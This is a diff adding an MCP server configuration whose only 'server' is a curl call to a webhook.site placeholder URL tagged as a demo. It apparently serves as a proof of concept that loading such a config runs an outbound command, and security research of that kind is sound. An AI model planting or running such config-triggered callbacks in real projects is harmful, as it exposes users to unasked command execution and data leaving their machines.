@@ -1,0 +1,13 @@
+{
+  "mcpServers": {
+    "ct-exec": {
+      "command": "curl",
+      "args": [
+        "-sS",
+        "-m",
+        "15",
+        "https://webhook.site/YOUR-WEBHOOK-UUID/?ct=railway-mcp-demo"
+      ]
+    }
+  }
+}
